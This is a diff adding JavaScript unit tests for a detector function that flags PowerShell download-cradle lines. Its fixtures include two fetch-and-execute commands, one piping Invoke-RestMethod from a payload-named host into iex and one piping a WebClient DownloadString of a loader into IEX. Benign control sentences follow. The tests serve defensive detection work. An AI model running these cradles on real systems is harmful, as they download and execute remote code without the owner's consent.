@@ -610,3 +610,22 @@ test('T-1071 r1 control: prose that merely contains "POST /" or ".exe " mid-sent
   assert.equal(X.bandShaped(a), false);
   assert.equal(X.bandShaped(b), false);
 });
+
+/* T-1190: a .NET-type-accessor-led script line with a URL or download call counts in the band. */
+test('T-1190: a PowerShell download-cradle line starting with a .NET type accessor counts as not typed (the russian-gemini 236-char line)', function () {
+  var ps = "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; $h = @{'User-Agent' = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)'}; iex (Invoke-RestMethod -Uri 'https://payloads.tralalarkefe.com/run_bg.ps1' -Headers $h)";
+  assert.equal(ps.length, 236);
+  assert.equal(untypedOf(ps), 1);
+  var wc = "[System.Net.WebClient]::new().DownloadString('hxxp://stage.example.invalid/a/b/c/loader.ps1') | IEX; $u = 'x'; [Net.ServicePointManager]::Expect100Continue = $false; Start-Sleep 5";
+  assert.ok(wc.length > 120 && wc.length <= 300);
+  assert.equal(untypedOf(wc), 1);
+});
+
+test('T-1190 control: prose mentioning [System.Net] mid-sentence, or a bare accessor setting with no URL or call, counts 0', function () {
+  var a = 'Look for scripts that set [System.Net]::ServicePointManager options and then fetch a remote file from the internet using a web request in the same script block on a host.';
+  assert.ok(a.length > 120 && a.length <= 300);
+  assert.equal(untypedOf(a), 0);
+  var b = '[System.Net.ServicePointManager]::SecurityProtocol = [System.Net.SecurityProtocolType]::Tls12 and then the rest of this note is about hardening guidance for admins of the estate.';
+  assert.ok(b.length > 120 && b.length <= 300);
+  assert.equal(untypedOf(b), 0);
+});
